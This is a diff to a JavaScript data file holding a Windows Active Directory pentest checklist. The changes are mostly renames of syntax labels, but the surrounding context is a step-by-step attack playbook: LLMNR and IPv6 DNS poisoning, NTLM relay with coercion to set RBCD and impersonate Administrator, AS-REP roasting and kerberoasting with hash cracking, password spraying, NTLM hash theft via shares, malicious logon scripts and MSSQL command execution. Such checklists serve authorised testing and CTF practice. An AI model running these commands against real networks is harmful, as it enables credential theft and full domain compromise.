@@ -6,7 +6,7 @@ checklist["windows_ad"] = [
                 title: "Detect & add networks (responder, ip route, nmap)",
                 description: "Find reachable subnets and hosts, add routes and sweep them.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "Passive discovery (responder analyze mode)",
@@ -61,7 +61,7 @@ nxc smb {{RHOST}} --generate-krb5-file /etc/krb5.conf
 # Note: pass a subnet instead of a single IP to check a whole range
 nxc smb {{RHOST}} --gen-relay-list relay_list.txt
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -71,7 +71,7 @@ nxc smb {{RHOST}} --gen-relay-list relay_list.txt
             {
                 title: "IPv6 DNS takeover (mitm6, ntlmrelayx.py)",
                 description: "Become the clients' IPv6 DNS server (mitm6) and relay to LDAPS.",
-                code_language: bash,
+                code_language: synt_bash,
                 code: `# Requirements:
 # - Your machine is on the internal AD network
 # - IPv6 enabled on clients (default) and rogue DHCPv6 not blocked
@@ -94,7 +94,7 @@ mitm6 -d '{{DOMAIN}}'.'{{ROOTDNS}}'
             {
                 title: "LLMNR poisoning (responder)",
                 description: "Poison LLMNR/NBT-NS and capture NTLMv2 hashes.",
-                code_language: bash,
+                code_language: synt_bash,
                 code: `# Requirements:
 # - this can be ran if your machine is part of the internal AD network
 # - it won't work if LLMNR and NBT-NS is disabled in the network
@@ -113,7 +113,7 @@ responder -I {{NIC}} -Pv
             {
                 title: "relay attacks (ntlmrelayx.py, nxc)",
                 description: "Relay captured authentications",
-                code_language: bash,
+                code_language: synt_bash,
                 code: ``,
                 command_list: [
                     {
@@ -208,7 +208,7 @@ coercer coerce -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}'
                 title: "NTLMv2 hash theft via writable share (ntlm_theft, responder)",
                 description: "Drop hash-stealing files on a writable share and capture NTLMv2 hashes.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "ntlm_theft + smbclient (null/guest write access)",
@@ -252,7 +252,7 @@ nxc smb {{RHOST}} -u '' -p '' --shares
 # Note: READ -> browse it; WRITE -> try NTLMv2 hash theft
 nxc smb {{RHOST}} -u 'guest' -p '' --shares
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "RID bruteforce (ridenum.py, nxc)",
@@ -267,7 +267,7 @@ ridenum.py {{RHOST}} 500 5000 Guest ''
 # Note: save the SidTypeUser names to users.txt
 nxc smb {{RHOST}} -u '' -p '' --rid-brute
 nxc smb {{RHOST}} -u 'Guest' -p '' --rid-brute`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Anonymous RPC enumeration (rpcclient)",
@@ -295,7 +295,7 @@ rpcclient $> queryuser 0x458
         Full Name   :
         Home Drive  :
         ....`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Anonymous LDAP enumeration (ldapsearch)",
@@ -316,13 +316,13 @@ ldapsearch -H ldap://{{RHOST}} -x -b "DC={{DOMAIN}},DC={{ROOTDNS}}"
 - vault
 - password
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Kerberos username enumeration (kerbrute)",
                 description: "Find valid usernames via Kerberos pre-auth (no lockouts).",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "Generic username wordlists",
@@ -371,13 +371,13 @@ python3 ADUserGen/AD_usernames_generator.py -u users.txt -o possible_users.txt
                 code: `# 1. AS-REP roast users.txt (no password needed)
 GetNPUsers.py '{{DOMAIN}}'.'{{ROOTDNS}}'/ -usersfile users.txt -format hashcat -outputfile asreproast.txt
 
-# 1a. Alternative with nxc (also works with a user list and an empty password)
-nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --asreproast asreproast.txt
+# 1a. Alternative with nxc (user list with an empty password)
+nxc ldap {{RHOST}} -u users.txt -p '' --asreproast asreproast.txt
 
 # 1b. kerbrute: enumerate users and save AS-REP hashes
 # Note: crack the hashes with hashcat mode 18200
 kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} users.txt --hash-file asreproast.txt`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Password spraying (nxc)",
@@ -398,13 +398,13 @@ cat users.txt | awk '{print toupper($0)}' > users-uppercase.txt
 nxc smb {{RHOST}} -u users.txt -p users-lowercase.txt
 nxc smb {{RHOST}} -u users.txt -p users-uppercase.txt
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Password spraying (cewl, keywords & seasons)",
                 description: "Spray passwords from the website or season/year combinations.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "Website wordlist (cewler, munge.py)",
@@ -464,13 +464,13 @@ nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --users-export users.txt 
 # 3. Users with badPwdCount and description (check before spraying)
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --users
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "ADWS/ LDAP - Domain dump (adwsdomaindump, ldapdomaindump)",
                 description: "Dump users, groups, computers and policies to readable files.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "ADWSDomaindump over ADWS, port 9389 (stealthier)",
@@ -517,13 +517,13 @@ nxc ldap '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSW
 # 1b. Or collect with rusthound-ce (-z zips the output)
 # Note: import in BloodHound CE, mark owned users, check their paths
 rusthound-ce --domain '{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' -z`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Quick-win vulnerabilities (nxc)",
                 description: "Check for known vulnerabilities with nxc modules (detection only).",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "CVE enum, GPP, tombstone objects",
@@ -558,7 +558,7 @@ GetUserSPNs.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}' -dc-ip {
 # 1a. Alternative with nxc
 # Note: crack the hashes with hashcat mode 13100 (RC4) or 19700 (AES256)
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --kerberoast kerberoast.txt`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "ESC vulnerabilities (certipy)",
@@ -569,13 +569,13 @@ certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {
 
 # 1a. On SSL errors: plain LDAP (389), simple bind
 certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled -ldap-scheme ldap -ldap-port 389 -no-ldap-signing -no-ldap-channel-binding -ldap-simple-auth`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Authenticated share enumeration (nxc, smbcacls, smbclient)",
                 description: "List, spider and download your accessible shares; check permissions.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "nxc - list shares & spider their contents",
@@ -613,7 +613,7 @@ put <file.txt>
             {
                 title: "SMB relay to LDAPS with coercion (coerce_plus, ntlmrelayx.py, RBCD)",
                 description: "Coerce + relay to LDAPS to set RBCD, then impersonate Administrator.",
-                code_language: bash,
+                code_language: synt_bash,
                 code: `# Summary: ntlmrelayx creates a computer account with RBCD on the coerced host,
 # so the new account can impersonate any user on that machine via S4U2Proxy
 
@@ -639,22 +639,22 @@ nxc smb {{TARGET_HOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{R
 # [*] (SMB): Authenticating against ldaps://{{DOMAIN}}.{{ROOTDNS}} SUCCEED
 # [*] Adding new computer with username: XXXXXXXX$ and password: YYYYYYYY result: OK
 # [*] Delegation rights modified succesfully!
-# [*] XXXXXXXX$ can now impersonate users on {{TARGET_NAME}}$ via S4U2Proxy
+# [*] XXXXXXXX$ can now impersonate users on {{TARGET_HOST}}$ via S4U2Proxy
 
 # 4. CIFS ticket as Administrator, with the new computer account
-impacket-getST -spn 'cifs/{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate "Administrator" '{{DOMAIN}}'/'{{NEW_COMPUTER}}$':'{{NEW_PASSWORD}}' -dc-ip {{RHOST}}
+impacket-getST -spn 'cifs/{{TARGET_HOST}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate "Administrator" '{{DOMAIN}}'/'{{NEW_COMPUTER}}$':'{{NEW_PASSWORD}}' -dc-ip {{RHOST}}
 
 # 5. Use the ticket (e.g. nxc or psexec.py)
-export KRB5CCNAME=Administrator@{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}@{{DOMAIN}}.{{ROOTDNS}}.ccache
-nxc smb {{target_hostname}} --use-kcache
-psexec.py -k {{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}`
+export KRB5CCNAME=Administrator@{{TARGET_HOST}}.{{DOMAIN}}.{{ROOTDNS}}@{{DOMAIN}}.{{ROOTDNS}}.ccache
+nxc smb {{TARGET_HOST}} --use-kcache
+psexec.py -k {{TARGET_HOST}}.{{DOMAIN}}.{{ROOTDNS}}`
             },
             {
                 title: "Dump AD DNS records (adidnsdump)",
                 description: "Dump all AD DNS records - find hidden hosts.",
                 code: `# 1. All DNS records to CSV (-r resolves hidden records)
 adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile dns_records.csv -r`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Writable objects & attributes (bloodyAD)",
@@ -665,13 +665,13 @@ bloodyAD -u {{USERNAME}} -p '{{PASSWORD}}' -d {{DOMAIN}}.{{ROOTDNS}} --host {{HO
 # 2. Set a user's logon script (runs at its next logon)
 # Note: pwn.bat must exist in NETLOGON (= SYSVOL/scripts)
 bloodyAD -u {{USERNAME}} -p '{{PASSWORD}}' -d {{DOMAIN}}.{{ROOTDNS}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} set object {{SAM.USERNAME}} scriptPath -v 'pwn.bat'`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Enumeration & exploitation (mssqlclient.py)",
                 description: "MSSQL: capture the service hash, impersonate, run commands, linked servers.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "Connect, capture a hash & impersonate logins",
@@ -748,7 +748,7 @@ EXEC ('SELECT 1') AT [SQL07]
                 title: "SPN Hijacking (findDelegation.py)",
                 description: "Move a delegated SPN to the DC and get a ticket for it as Administrator.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "Generic steps",
@@ -817,7 +817,7 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
                 title: "Domain enumeration (adcheck, linwinpwn)",
                 description: "Utilize tooling for a complete AD enumeration check.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "adcheck",
@@ -844,7 +844,7 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M timeroast
 
 # 2. Crack the hashes with hashcat (mode 31300)
 hashcat -m 31300 timeroast.txt /usr/share/wordlists/rockyou.txt`,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -867,7 +867,7 @@ Find-AdmPwdExtendedRights
 
 # 4. Computers with LAPS (password shown if you may read it)
 Get-LAPSComputers`,
-                code_language: powershell,
+                code_language: synt_powershell,
                 // command_list: [
                 //     {
                 //         "description": "",
@@ -880,7 +880,7 @@ Get-LAPSComputers`,
                 description: "Find credentials and sensitive files on all domain shares.",
                 code: `# 1. Find interesting files on domain shares (log: snaffler.log)
 Snaffler.exe -s -d {{DOMAIN}}.{{ROOTDNS}} -o snaffler.log -v data`,
-                code_language: powershell,
+                code_language: synt_powershell,
             },
         ]
     },
